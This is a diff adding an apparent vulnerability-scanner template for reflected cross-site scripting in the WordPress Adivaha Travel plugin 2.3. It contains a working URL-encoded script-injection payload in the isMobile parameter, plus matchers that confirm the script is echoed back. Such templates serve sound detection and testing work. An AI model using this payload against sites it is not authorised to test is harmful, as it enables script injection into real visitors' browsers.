@@ -1,0 +1,27 @@
+id: wp-adivaha-xss
+info:
+  name: WordPress Adivaha Travel Plugin 2.3 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wordpress
+  - wp
+  - wp-plugin
+  - xss
+  - adivaha
+  - travel
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/mobile-app/v3/?pid=77A89299&isMobile=%20clq95%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3Elb1ra'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains_all(body, "<script>alert(document.domain)</script>", "travelpayout_flight")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
